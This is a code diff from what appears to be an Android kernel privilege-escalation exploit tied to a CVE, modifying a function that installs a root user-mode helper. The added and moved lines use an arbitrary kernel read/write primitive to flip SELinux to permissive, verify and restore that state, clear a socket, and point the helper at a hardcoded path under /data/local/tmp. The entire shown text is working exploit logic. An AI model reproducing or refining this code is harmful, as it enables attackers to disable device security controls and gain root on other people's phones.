@@ -166,7 +166,13 @@ static int install_workqueue_umh_root(int fd) {
   memset(&umh_data, 0, sizeof(umh_data));
   const char *root_umh_path = ROOT_UMH_PATH;
 #if defined(APP_PAYLOAD) && APP_PAYLOAD
+#if defined(RMG_DIAG_USE_CUSTOM_ROOT_HELPER) && \
+    RMG_DIAG_USE_CUSTOM_ROOT_HELPER
+  const char *app_root_umh_path =
+      "/data/local/tmp/ksu-registration-diagnostic-helper";
+#else
   const char *app_root_umh_path = getenv("CVE43499_ROOT_HELPER");
+#endif
   if (!app_root_umh_path || app_root_umh_path[0] != '/') {
     pr_error("root umh missing CVE43499_ROOT_HELPER\n");
     return 0;
@@ -212,20 +218,16 @@ static int install_workqueue_umh_root(int fd) {
 
   uint8_t selinux_canonical_before = 0xff;
   uint8_t selinux_canonical_after = 0xff;
-  kernel_read_data(fd, selinux_addr, &selinux_canonical_before,
-                   sizeof(selinux_canonical_before));
-
-  unlink(ROOT_SOCKET_PATH);
-  int selinux_ok = kernel_write_data(
-      fd, selinux_addr, &permissive, sizeof(permissive)) ==
-      (ssize_t)sizeof(permissive);
-  kernel_read_data(fd, selinux_addr, &selinux_canonical_after,
-                   sizeof(selinux_canonical_after));
-  pr_info("root selinux addr=%016zx before=%u after=%u write=%d\n",
-          selinux_addr, selinux_canonical_before,
-          selinux_canonical_after, selinux_ok);
-  if (!selinux_ok || selinux_canonical_after != 0) {
-    pr_error("root umh selinux write failed\n");
+  errno = 0;
+  ssize_t selinux_read_ret = kernel_read_data(
+      fd, selinux_addr, &selinux_canonical_before,
+      sizeof(selinux_canonical_before));
+  int selinux_read_errno = errno;
+  if (selinux_read_ret != (ssize_t)sizeof(selinux_canonical_before) ||
+      selinux_canonical_before > 1) {
+    pr_error("root umh invalid selinux state read=%zd errno=%d value=%u\n",
+             selinux_read_ret, selinux_read_errno,
+             selinux_canonical_before);
     return 0;
   }
 
@@ -263,6 +265,60 @@ static int install_workqueue_umh_root(int fd) {
              color, refcnt, nr_active, max_active);
     return 0;
   }
+
+  errno = 0;
+  ssize_t selinux_write_ret = kernel_write_data(
+      fd, selinux_addr, &permissive, sizeof(permissive));
+  int selinux_write_errno = errno;
+  errno = 0;
+  ssize_t selinux_readback_ret = kernel_read_data(
+      fd, selinux_addr, &selinux_canonical_after,
+      sizeof(selinux_canonical_after));
+  int selinux_readback_errno = errno;
+  int selinux_ok =
+      selinux_write_ret == (ssize_t)sizeof(permissive) &&
+      selinux_readback_ret == (ssize_t)sizeof(selinux_canonical_after) &&
+      selinux_canonical_after == permissive;
+  pr_info("root selinux addr=%016zx before=%u after=%u write=%zd/%d "
+          "readback=%zd/%d ok=%d\n",
+          selinux_addr, selinux_canonical_before,
+          selinux_canonical_after, selinux_write_ret, selinux_write_errno,
+          selinux_readback_ret, selinux_readback_errno, selinux_ok);
+  if (!selinux_ok) {
+    pr_error("root umh selinux write failed\n");
+    return 0;
+  }
+
+  errno = 0;
+  int socket_unlink_ret = unlink(ROOT_SOCKET_PATH);
+  int socket_unlink_errno = socket_unlink_ret == 0 ? 0 : errno;
+  if (socket_unlink_ret != 0 && socket_unlink_errno != ENOENT) {
+    uint8_t selinux_restore_value = selinux_canonical_before;
+    uint8_t selinux_restore_after = 0xff;
+    errno = 0;
+    ssize_t selinux_restore_ret = kernel_write_data(
+        fd, selinux_addr, &selinux_restore_value,
+        sizeof(selinux_restore_value));
+    int selinux_restore_errno = errno;
+    errno = 0;
+    ssize_t selinux_restore_read_ret = kernel_read_data(
+        fd, selinux_addr, &selinux_restore_after,
+        sizeof(selinux_restore_after));
+    int selinux_restore_read_errno = errno;
+    int selinux_restore_ok =
+        selinux_restore_ret == (ssize_t)sizeof(selinux_restore_value) &&
+        selinux_restore_read_ret == (ssize_t)sizeof(selinux_restore_after) &&
+        selinux_restore_after == selinux_restore_value;
+    pr_error("root umh stale socket cleanup failed errno=%d; "
+             "selinux restore=%d write=%zd/%d readback=%zd/%d value=%u\n",
+             socket_unlink_errno, selinux_restore_ok,
+             selinux_restore_ret, selinux_restore_errno,
+             selinux_restore_read_ret, selinux_restore_read_errno,
+             selinux_restore_after);
+    return 0;
+  }
+  pr_info("root umh stale socket cleanup ret=%d errno=%d\n",
+          socket_unlink_ret, socket_unlink_errno);
 
   uintptr_t inflight_addr =
       pwq + PWQ_NR_IN_FLIGHT_OFF + color * sizeof(uint32_t);
